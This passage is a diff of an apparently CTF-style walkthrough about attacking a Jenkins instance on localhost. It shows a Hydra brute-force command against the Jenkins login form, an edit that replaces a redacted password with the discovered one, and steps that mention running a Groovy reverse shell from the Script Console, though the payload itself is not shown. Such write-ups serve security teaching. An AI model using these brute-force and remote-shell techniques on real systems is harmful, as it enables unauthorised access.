@@ -187,7 +187,7 @@ Navigating to `http://127.0.0.1:8080` in a local browser revealed a **Jenkins** 
    ```bash
    hydra -l admin -P /usr/share/wordlists/rockyou.txt 127.0.0.1 -s 8080 http-post-form "/j_acegi_security_check:j_username=^USER^&j_password=^PASS^:Invalid username or password"
    ```
-   * **Discovered Credentials:** `admin : <REDACTED_PASSWORD>`
+   * **Discovered Credentials:** `admin : spongebob`
 2. Navigated to **Manage Jenkins > Script Console** (`/script`).
 3. Executed a Groovy reverse shell payload to gain access to the Jenkins Docker container:
 
